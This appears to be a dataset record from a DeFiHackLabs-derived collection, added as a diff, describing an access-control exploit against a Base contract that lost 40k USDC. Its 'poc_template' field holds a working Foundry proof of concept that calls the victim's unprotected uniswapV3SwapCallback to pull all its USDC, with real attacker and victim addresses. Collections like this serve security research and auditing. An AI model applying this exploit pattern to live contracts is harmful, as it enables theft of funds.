@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250820_0x8d2e",
+  "slug": "0x8d2e_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "0x8d2e",
+  "attack_date": "2025-08-20",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "0x8d2e - Access Control - Lost: 40k USDC - Lost: 40k USDC",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 40k USDC\n// Attacker : https://basescan.org/address/0x4efd5f0749b1b91afdcd2ecf464210db733150e0\n// Attack Contract : https://basescan.org/address/0x2a59ac31c58327efcbf83cc5a52fae1b24a81440\n// Vulnerable Contract : https://basescan.org/address/0x8d2Ef0d39A438C3601112AE21701819E13c41288\n// Attack Tx : https://basescan.org/tx/0x6be0c4b5414883a933639c136971026977df4737b061f864a4a04e4bd7f07106\n\n// @Info\n// Vulnerable Contract Code : https://basescan.org/address/0x8d2Ef0d39A438C3601112AE21701819E13c41288#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1958354933247590450\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\naddress constant USDC_ADDR = 0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913;\naddress constant VICTIM = 0x8d2Ef0d39A438C3601112AE21701819E13c41288;\n\ncontract Contract0x8d2e is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 34459414 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", blocknumToForkFrom);\n        fundingToken = USDC_ADDR;\n    }\n\n    function testExploit() public balanceLog {\n        uint256 balance = IERC20(USDC_ADDR).balanceOf(VICTIM);\n        bytes memory data= abi.encode(USDC_ADDR, address(this));\n        // The victim contract (0x8d2e) lacks access control in its uniswapV3SwapCallback function.\n        // As a result, it transfers all USDC to the address specified in the parameters.\n        IVictim(VICTIM).uniswapV3SwapCallback(int256(balance), 0, data);\n    }\n}\n\ninterface IVictim {\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-08/0x8d2e_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "40k USDC"
+  }
+}
